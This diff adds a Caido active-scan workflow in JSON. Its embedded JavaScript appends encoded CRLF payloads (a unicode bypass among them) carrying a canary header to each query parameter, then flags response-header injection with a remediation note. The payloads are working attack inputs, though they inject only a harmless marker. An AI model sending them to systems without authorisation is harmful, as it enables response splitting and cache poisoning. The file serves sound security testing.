@@ -1,0 +1,91 @@
+{
+  "description": "Injects encoded CR/LF sequences carrying a custom header + canary into params, then checks whether the server reflects our header into the RESPONSE headers (response splitting / header injection -> cache poisoning, XSS via Set-Cookie, etc.).",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 CRLF Injection / Response Splitting Prober\n * ============================================================================\n *  WHAT IT DOES\n *    Injects encoded CR/LF sequences carrying a custom header + canary into\n *    params, then checks whether the server reflects our header into the\n *    RESPONSE headers (response splitting / header injection -> cache poisoning,\n *    XSS via Set-Cookie, etc.).\n *\n *  HOW TO RUN  (ACTIVE \u2014 right-click a request)\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"no request\"); return; }\n  const rid = Math.random().toString(36).slice(2, 8);\n  const hdrName = \"x-crlf-\" + rid;\n  const payloads = [\n    `%0d%0a${hdrName}:${rid}`,\n    `%0a${hdrName}:${rid}`,\n    `%E5%98%8A%E5%98%8D${hdrName}:${rid}`, // unicode CRLF bypass\n    `\\r\\n${hdrName}:${rid}`,\n  ];\n  const params = (request.getQuery() || \"\").split(\"&\").filter(Boolean).map((p) => p.split(\"=\")[0]);\n  const targets = params.length ? params : [null];\n  let hit = false;\n  for (const name of targets) for (const pl of payloads) {\n    const spec = request.toSpec();\n    if (name) {\n      const parts = (request.getQuery() || \"\").split(\"&\").filter(Boolean).filter((p) => p.split(\"=\")[0] !== name);\n      parts.push(name + \"=\" + pl); // deliberately NOT re-encoding so raw CRLF reaches server\n      try { spec.setQuery(parts.join(\"&\")); } catch (e) { continue; }\n    } else {\n      try { spec.setPath(request.getPath() + \"?q=\" + pl); } catch (e) { continue; }\n    }\n    let res; try { res = await sdk.requests.send(spec); } catch (e) { continue; }\n    let reflected = false;\n    try { const h = res.response.getHeaders() || {}; for (const k in h) if (k.toLowerCase() === hdrName) reflected = true; } catch (e) {}\n    if (reflected) {\n      hit = true;\n      sdk.console.log(`[CRLF] \"${name || \"path\"}\" injected response header via: ${pl}`);\n      await sdk.findings.create({ title: `CRLF / response-header injection \u2014 \"${name || \"path\"}\"`, description: `Injecting CRLF via \"${name || \"path\"}\" (${pl}) on ${request.getPath()} (${request.getHost()}) caused our header \"${hdrName}\" to appear in the RESPONSE. This enables response splitting, cache poisoning, cookie injection, and header-based XSS. Fix: strip CR/LF from values used in headers. See payloads/headers/.`, reporter: \"Active: CRLF Injection\", request: res.request });\n      break;\n    }\n  }\n  if (!hit) sdk.console.log(\"CRLF: injected header not reflected in response headers.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "fc937e52-5b4a-4aeb-b6a7-700f58c4a98c",
+  "kind": "active",
+  "name": "CRLF Injection / Response Splitting Prober"
+}
